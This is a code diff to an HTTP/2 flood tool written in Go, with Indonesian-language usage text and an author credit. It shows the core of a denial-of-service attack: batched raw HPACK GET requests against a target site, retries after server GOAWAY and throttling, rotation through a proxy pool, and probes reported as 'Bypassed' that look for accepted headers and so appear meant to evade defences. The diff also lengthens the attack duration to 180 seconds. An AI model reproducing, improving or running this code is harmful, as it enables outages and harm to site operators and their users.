+					headers: generateRequest(rng, host, path, cookie, cfg, mhl),
+					tries:   0,
+				})
+			}
+
+			throttled := false
+			deadline := time.Now().Add(3 * time.Second)
+			for int(atomic.LoadInt32(&conn.activeStreams))+len(batch) > maxConc {
+				if time.Now().After(deadline) {
+					throttled = true
+					break
+				}
+				select {
+				case <-conn.streamDoneCh:
+				case <-ctx.Done():
+					return
+				case <-time.After(100 * time.Millisecond):
+				}
+			}
+			if throttled {
+				for _, p := range batch {
+					if p.tries < MaxRetries {
+						pending = append(pending, p)
+					}
+				}
+				if len(pending) > BatchSize*3 {
+					pending = pending[:BatchSize*3]
+				}
 				break
+			}
+
+			var wireBuf bytes.Buffer
+			mfs := atomic.LoadUint32(&conn.maxFrameSize)
+			if mfs == 0 {
+				mfs = 16384
+			}
+			for _, p := range batch {
+				var pbuf bytes.Buffer
+				conn.encoder.EncodeHeaders(p.headers, &pbuf)
+				sid := conn.nextStreamID()
+				buildHeadersFrameSafe(sid, pbuf.Bytes(), &wireBuf, mfs)
+			}
+
+			atomic.AddInt32(&conn.activeStreams, int32(len(batch)))
+
+			if err := conn.writeRaw(wireBuf.Bytes()); err != nil {
+				atomic.AddInt32(&conn.activeStreams, -int32(len(batch)))
+				for _, p := range batch {
+					if p.tries < MaxRetries {
+						pending = append(pending, p)
+					}
+				}
+				if len(pending) > BatchSize*3 {
+					pending = pending[:BatchSize*3]
+				}
+				break
+			}
+
+			lastBatch = batch
+		}
+
+		if len(lastBatch) > 0 && conn.hadGoaway() {
+			for _, p := range lastBatch {
+				if p.tries < MaxRetries {
+					pending = append(pending, p)
+				}
+			}
+			if len(pending) > BatchSize*3 {
+				pending = pending[:BatchSize*3]
 			}
 		}
 
@@ -1349,15 +1784,15 @@ func runAttack(tgt string, dur int, cookie string) {
 		probeMu.Unlock()
 		fmt.Printf("[ Bypassed ] ▶ [ %-10s ] ▶ [ %d%% ]\n", name, (d*100)/9)
 	}
-	go probe("PMP", func() { cfg.MaxPath = PMP(host, path, randomProxy()) })
-	go probe("PMH", func() { cfg.MaxHeader = PMH(host, path, randomProxy()) })
-	go probe("PHR", func() { cfg.Supported = PHR(host, path, randomProxy()) })
-	go probe("HSP", func() { cfg.HTTPVersion = HSUPPORT(host, randomProxy()) })
-	go probe("ORIGIN", func() { cfg.ValidOrigins = ORIGIN(host, path, randomProxy()) })
-	go probe("UA", func() { cfg.ValidUAs = UA_TEST(host, path, randomProxy()) })
-	go probe("REFFERER", func() { cfg.ValidReferers = REFFERER(host, path, randomProxy()) })
-	go probe("ENCOD", func() { cfg.ValidEncodings = ENCOD(host, path, randomProxy()) })
-	go probe("CACHE", func() { cfg.ValidCache = CACH(host, path, randomProxy()) })
+	go probe("PMP", func() { cfg.MaxPath = PMP(host, path) })
+	go probe("PMH", func() { cfg.MaxHeader = PMH(host, path) })
+	go probe("PHR", func() { cfg.Supported = PHR(host, path) })
+	go probe("HSP", func() { cfg.HTTPVersion = HSUPPORT(host) })
+	go probe("ORIGIN", func() { cfg.ValidOrigins = ORIGIN(host, path) })
+	go probe("UA", func() { cfg.ValidUAs = UA_TEST(host, path) })
+	go probe("REFFERER", func() { cfg.ValidReferers = REFFERER(host, path) })
+	go probe("ENCOD", func() { cfg.ValidEncodings = ENCOD(host, path) })
+	go probe("CACHE", func() { cfg.ValidCache = CACH(host, path) })
 	wg.Wait()
 
 	fmt.Println("━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n")
@@ -1390,15 +1825,15 @@ func runAttack(tgt string, dur int, cookie string) {
 	printInfo("Author", "Diz Flyze Ofc              ", "True")
 	printInfo("Target", host, "")
 	printInfo("Port  ", "443                        ", "True")
-	printInfo("Method", "HEAD   ", "True")
-	printInfo("Mode  ", "Blast Web              ", "True")
+	printInfo("Method", "GET (H2 raw+HPACK lite)   ", "True")
+	printInfo("Mode  ", "LOW-LEVEL H2+concurrent   ", "True")
 	printInfo("Worker", fmt.Sprintf("%d                       ", Workers), "True")
-	printInfo("Batch ", fmt.Sprintf("%d                       ", BatchSize), "True")
+	printInfo("Batch ", fmt.Sprintf("%d                        ", BatchSize), "True")
 	if len(proxyPool) > 0 {
 		printInfo("Proxy ", fmt.Sprintf("%-27d", len(proxyPool)), "True")
 		printInfo("P-Type", fmt.Sprintf("%-27s", defaultProxyScheme), "True")
 	} else {
-		printInfo("Proxy ", "DIRECT      ", "")
+		printInfo("Proxy ", "DIRECT (no proxy.txt)      ", "")
 	}
 	printInfo("HTTP  ", fmt.Sprintf("%-24s   ", cfg.HTTPVersion), "True")
 	if cookie != "" {
@@ -1423,9 +1858,16 @@ func runAttack(tgt string, dur int, cookie string) {
 				return
 			case <-ticker.C:
 				el := int(time.Since(start).Seconds())
-				fmt.Printf("\r%s〇%s %sTime  %s %s:%s %s%02d/%ds%s                    %s[%s%s%s]\033[K",
+				stats := fmt.Sprintf("O:%d F:%d G:%d R:%d",
+					atomic.LoadInt64(&statOpen),
+					atomic.LoadInt64(&statFail),
+					atomic.LoadInt64(&statGOAWAY),
+					atomic.LoadInt64(&statRST))
+				fmt.Printf("\r%s〇%s %sTime  %s %s:%s %s%02d/%ds%s  [%s]  %s[%s%s%s]\033[K",
 					IJO, HAPUS, PUTIH, HAPUS, MERAH, HAPUS,
-					PUTIH, el, dur, HAPUS, MERAH, IJO, "True", MERAH)
+					PUTIH, el, dur, HAPUS,
+					stats,
+					MERAH, IJO, "True", MERAH)
 			}
 		}
 	}()
@@ -1450,6 +1892,11 @@ func runAttack(tgt string, dur int, cookie string) {
 	case <-doneCh:
 	}
 	fmt.Println()
+	fmt.Printf("[stats] open=%d fail=%d goaway=%d rst=%d\n",
+		atomic.LoadInt64(&statOpen),
+		atomic.LoadInt64(&statFail),
+		atomic.LoadInt64(&statGOAWAY),
+		atomic.LoadInt64(&statRST))
 }
 
 func main() {
@@ -1467,7 +1914,7 @@ func main() {
 
 	args := flag.Args()
 	if len(args) < 1 {
-		fmt.Println("Cara pakai: H2-FLOW.go [-proxy http|socks5] <target> <duration> <cookie>")
+		fmt.Println("Cara pakai: new.go [-proxy http|socks5] <target> <duration> <cookie>")
 		os.Exit(1)
 	}
 
@@ -1475,9 +1922,9 @@ func main() {
 	dur := 0
 	if len(args) >= 2 {
 		if d, err := strconv.Atoi(args[1]); err == nil && d > 0 {
-			if d > 120 {
-				fmt.Println("Durasi maksimal 120s")
-				dur = 120
+			if d > 180 {
+				fmt.Println("Durasi maksimal 180s")
+				dur = 180
 			} else {
 				dur = d
 			}
@@ -1488,7 +1935,7 @@ func main() {
 		cookie = args[2]
 	}
 	if dur == 0 {
-		dur = 120
+		dur = 180
 	}
 	runAttack(tgt, dur, cookie)
 }
